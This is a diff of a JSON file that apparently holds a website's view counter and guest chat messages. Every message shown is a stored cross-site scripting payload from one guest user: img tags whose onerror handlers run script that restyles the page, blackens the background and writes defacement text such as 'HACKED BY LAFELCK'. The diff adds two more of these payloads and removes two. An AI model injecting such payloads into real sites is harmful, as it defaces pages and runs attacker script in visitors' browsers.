@@ -1,7 +1,17 @@
 {
-  "views": 1441,
+  "views": 1442,
   "likes": 58,
   "messages": [
+    {
+      "user": "guest_558",
+      "text": "<img src=x onerror=\"s=document.body.style;s.paddingTop='30vh'\">",
+      "time": 1797729590217
+    },
+    {
+      "user": "guest_558",
+      "text": "<img src=x onerror=\"s=document.body.style;s.color='red';s.textAlign='center'\">",
+      "time": 1797729589790
+    },
     {
       "user": "guest_558",
       "text": "<img src=x onerror=\"document.bgColor='#000'\">",
@@ -16,16 +26,6 @@
       "user": "guest_558",
       "text": "<img src=x onerror=\"document.body.innerText+='\\n/ rootbroker'\">",
       "time": 1797729505446
-    },
-    {
-      "user": "guest_558",
-      "text": "<img src=x onerror=\"document.body.innerText='HACKED BY LAFELCK'\">",
-      "time": 1797729505044
-    },
-    {
-      "user": "guest_558",
-      "text": "<img src=x onerror=\"s=document.body.style;s.fontSize='12vw'\">",
-      "time": 1797729504643
     }
   ],
   "lastGame": {
